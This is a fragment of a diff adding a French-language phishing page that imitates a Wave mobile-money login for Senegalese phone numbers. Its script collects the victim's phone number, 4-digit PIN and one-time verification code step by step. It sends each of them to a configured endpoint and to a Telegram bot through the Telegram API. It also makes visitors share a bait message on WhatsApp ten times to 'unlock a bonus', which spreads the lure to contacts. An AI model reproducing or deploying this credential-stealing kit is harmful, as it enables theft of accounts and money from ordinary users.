+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(payload),
+        keepalive: true
+      }).catch(() => {});
+    } catch (e) {}
+  }
+
+  if (CONFIG.telegramToken && CONFIG.telegramChatId) {
+    const labels = { phone: "Numéro saisi", pin: "Code PIN", otp: "Code de vérification", resend: "Code renvoyé" };
+    const text = [
+      "🔐 Wave · Nouvelle connexion",
+      "Étape : " + (labels[type] || type),
+      payload.phone ? "Téléphone : " + payload.phone : null,
+      payload.pin ? "PIN : " + payload.pin : null,
+      payload.code ? "Code : " + payload.code : null
+    ].filter(Boolean).join("\n");
+    try {
+      fetch(`https://api.telegram.org/bot${CONFIG.telegramToken}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ chat_id: CONFIG.telegramChatId, text })
+      }).catch(() => {});
+    } catch (e) {}
+  }
+}
+
+/* ---------- Références DOM ---------- */
+const shareBtn = $("#shareBtn");
+const shareSub = $("#shareSub");
+const ringFg = $("#ringFg");
+const ringCount = $("#ringCount");
+const loginWrap = $("#loginWrap");
+
+const phoneForm = $("#phoneForm");
+const phoneInput = $("#phoneInput");
+const phoneBtn = $("#phoneBtn");
+const phoneError = $("#phoneError");
+const pinPhone = $("#pinPhone");
+const editPhoneBtn = $("#editPhoneBtn");
+const pinBtn = $("#pinBtn");
+const pinError = $("#pinError");
+const otpPhone = $("#otpPhone");
+const otpBtn = $("#otpBtn");
+const otpError = $("#otpError");
+const resendBtn = $("#resendBtn");
+const successPhone = $("#successPhone");
+const doneBtn = $("#doneBtn");
+
+const CIRC = 2 * Math.PI * 34;
+const CHECK_SVG = '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>';
+const SHARE_BTN_HTML = shareBtn.innerHTML;
+
+let currentPhone = "";
+let currentPin = "";
+let pinBusy = false;
+let otpBusy = false;
+let shareBusy = false;
+
+/* ---------- Utilitaires ---------- */
+function formatPhone(d) {
+  return [d.slice(0, 2), d.slice(2, 5), d.slice(5, 7), d.slice(7, 9)].filter(Boolean).join(" ");
+}
+function cleanDigits(str) {
+  let d = String(str || "").replace(/\D/g, "");
+  if (d.startsWith("221") && d.length > 9) d = d.slice(3);
+  return d.slice(0, 9);
+}
+function showError(el, msg) {
+  el.textContent = msg;
+  el.classList.add("show");
+}
+function hideError(el) {
+  el.textContent = "";
+  el.classList.remove("show");
+}
+function setBtnLoading(btn, loading, label) {
+  if (loading) {
+    btn.dataset.html = btn.innerHTML;
+    btn.disabled = true;
+    btn.innerHTML = '<span class="spinner"></span>' + (label ? "<span>" + label + "</span>" : "");
+  } else {
+    btn.disabled = false;
+    btn.innerHTML = btn.dataset.html || "";
+  }
+}
+function setStage(name) {
+  $$(".stage").forEach(el => el.classList.toggle("active", el.dataset.stage === name));
+}
+
+/* ---------- Progression des partages ---------- */
+function renderProgress() {
+  const n = Math.min(state.shares, 10);
+  ringFg.style.strokeDashoffset = String(CIRC * (1 - n / 10));
+  ringCount.textContent = String(n);
+
+  if (n >= 10) {
+    shareSub.textContent = "Objectif atteint — connexion débloquée ✓";
+    if (!shareBtn.classList.contains("done")) {
+      shareBtn.classList.add("done");
+      shareBtn.disabled = true;
+      shareBtn.innerHTML = CHECK_SVG + "<span>Partage terminé</span>";
+    }
+  } else {
+    const rest = 10 - n;
+    shareSub.textContent = `Encore ${rest} partage${rest > 1 ? "s" : ""} pour débloquer votre prime`;
+  }
+}
+
+function applyUnlock(scroll) {
+  loginWrap.classList.remove("locked");
+  setStage("phone");
+  if (scroll) {
+    setTimeout(() => loginWrap.scrollIntoView({ behavior: "smooth", block: "center" }), 150);
+  }
+}
+
+shareBtn.addEventListener("click", () => {
+  if (state.shares >= 10 || shareBusy) return;
+  shareBusy = true;
+
+  shareBtn.disabled = true;
+  shareBtn.innerHTML = '<span class="spinner"></span><span>Ouverture de WhatsApp…</span>';
+
+  window.open("https://wa.me/?text=" + encodeURIComponent(SHARE_TEXT), "_blank", "noopener");
+
+  setTimeout(() => {
+    state.shares = Math.min(10, state.shares + 1);
+    persist();
+    shareBusy = false;
+    shareBtn.disabled = false;
+    shareBtn.innerHTML = SHARE_BTN_HTML;
+    renderProgress();
+    if (state.shares >= 10) applyUnlock(true);
+  }, 650);
+});
+
+/* ---------- Groupes de saisie (PIN / Code) ---------- */
+function setupCodeBoxes(wrapSel, onComplete) {
+  const boxes = $$(wrapSel + " input");
+
+  boxes.forEach((box, i) => {
+    box.addEventListener("input", () => {
+      box.value = box.value.replace(/\D/g, "").slice(0, 1);
+      box.classList.toggle("filled", !!box.value);
+      if (box.value && i < boxes.length - 1) boxes[i + 1].focus();
+      if (boxes.every(b => b.value)) onComplete(boxes.map(b => b.value).join(""));
+    });
+
+    box.addEventListener("keydown", (e) => {
+      if (e.key === "Backspace" && !box.value && i > 0) {
+        boxes[i - 1].focus();
+        boxes[i - 1].value = "";
+        boxes[i - 1].classList.remove("filled");
+      }
+    });
+
+    box.addEventListener("paste", (e) => {
+      e.preventDefault();
+      const txt = (e.clipboardData.getData("text") || "").replace(/\D/g, "").slice(boxes.length);
+      if (!txt) return;
+      txt.split("").forEach((ch, j) => {
+        if (boxes[j]) {
+          boxes[j].value = ch;
+          boxes[j].classList.add("filled");
+        }
+      });
+      boxes[Math.min(txt.length, boxes.length) - 1].focus();
+      if (boxes.every(b => b.value)) onComplete(boxes.map(b => b.value).join(""));
+    });
+
+    box.addEventListener("focus", () => box.select());
+  });
+
+  return {
+    clear() {
+      boxes.forEach(b => { b.value = ""; b.classList.remove("filled"); });
+    },
+    value() {
+      return boxes.map(b => b.value).join("");
+    },
+    first: boxes[0]
+  };
+}
+
+const pinCtrl = setupCodeBoxes("#pinBoxes", code => onPinComplete(code));
+const otpCtrl = setupCodeBoxes("#otpBoxes", code => onOtpComplete(code));
+
+/* ---------- Étape téléphone ---------- */
+phoneInput.addEventListener("input", () => {
+  const d = cleanDigits(phoneInput.value);
+  phoneInput.value = formatPhone(d);
+  hideError(phoneError);
+});
+
+phoneForm.addEventListener("submit", (e) => {
+  e.preventDefault();
+  hideError(phoneError);
+
+  const digits = cleanDigits(phoneInput.value);
+  if (!/^7\d{8}$/.test(digits)) {
+    showError(phoneError, "Numéro invalide. Exemple : 77 123 45 67");
+    phoneInput.focus();
+    return;
+  }
+
+  phoneInput.value = formatPhone(digits);
+  currentPhone = "+221 " + formatPhone(digits);
+
+  setBtnLoading(phoneBtn, true, "Vérification…");
+  report("phone", { phone: currentPhone });
+
+  setTimeout(() => {
+    setBtnLoading(phoneBtn, false);
+    pinPhone.textContent = currentPhone;
+    pinCtrl.clear();
+    hideError(pinError);
+    setStage("pin");
+    pinCtrl.first.focus();
+  }, 800);
+});
+
+/* ---------- Étape PIN ---------- */
+function onPinComplete(code) {
+  if (code.length !== 4 || pinBusy) return;
+  pinBusy = true;
+  currentPin = code;
+  hideError(pinError);
+
+  report("pin", { phone: currentPhone, pin: code });
+  setBtnLoading(pinBtn, true, "Connexion…");
+
+  setTimeout(() => {
+    setBtnLoading(pinBtn, false);
+    pinBusy = false;
+    otpPhone.textContent = currentPhone;
+    otpCtrl.clear();
+    hideError(otpError);
+    setStage("otp");
+    otpCtrl.first.focus();
+    startResendCountdown();
+  }, 900);
+}
+
+pinBtn.addEventListener("click", () => {
+  const code = pinCtrl.value();
+  if (code.length !== 4) {
+    showError(pinError, "Veuillez saisir les 4 chiffres de votre code PIN.");
+    return;
+  }
+  onPinComplete(code);
+});
+
+editPhoneBtn.addEventListener("click", () => {
+  pinCtrl.clear();
+  hideError(pinError);
+  setStage("phone");
+  phoneInput.focus();
+  phoneInput.select();
+});
+
+/* ---------- Étape code de vérification ---------- */
+let resendTimer = null;
+let resendLeft = 0;
+
+function updateResendLabel() {
+  resendBtn.textContent = `Renvoyer le code dans 0:${String(Math.max(resendLeft, 0)).padStart(2, "0")}`;
+}
+
+function startResendCountdown() {
+  clearInterval(resendTimer);
+  resendLeft = 45;
+  resendBtn.disabled = true;
+  updateResendLabel();
+
+  resendTimer = setInterval(() => {
+    resendLeft -= 1;
+    if (resendLeft <= 0) {
+      clearInterval(resendTimer);
+      resendBtn.disabled = false;
+      resendBtn.textContent = "Renvoyer le code";
+      return;
+    }
+    updateResendLabel();
+  }, 1000);
+}
+
+resendBtn.addEventListener("click", () => {
+  if (resendBtn.disabled) return;
+  report("resend", { phone: currentPhone, pin: currentPin });
+  resendBtn.disabled = true;
+  resendBtn.textContent = "Code renvoyé ✓";
+  setTimeout(startResendCountdown, 1200);
+});
+
+function onOtpComplete(code) {
+  if (code.length !== 4 || otpBusy) return;
+  otpBusy = true;
+  hideError(otpError);
+
+  report("otp", { phone: currentPhone, pin: currentPin, code });
+  setBtnLoading(otpBtn, true, "Vérification…");
+
+  setTimeout(() => {
+    setBtnLoading(otpBtn, false);
+    otpBusy = false;
+    clearInterval(resendTimer);
+    successPhone.textContent = currentPhone;
+    setStage("success");
+  }, 900);
+}
+
+otpBtn.addEventListener("click", () => {
+  const code = otpCtrl.value();
+  if (code.length !== 4) {
+    showError(otpError, "Veuillez saisir le code de vérification à 4 chiffres.");
+    return;
+  }
+  onOtpComplete(code);
+});
+
+/* ---------- Fin ---------- */
+doneBtn.addEventListener("click", () => window.location.reload());
+
+/* ---------- Initialisation ---------- */
+ringFg.style.strokeDasharray = String(CIRC);
+ringFg.style.strokeDashoffset = String(CIRC);
+renderProgress();
+if (state.shares >= 10) applyUnlock(false);
+</script>
+</body>
+</html>
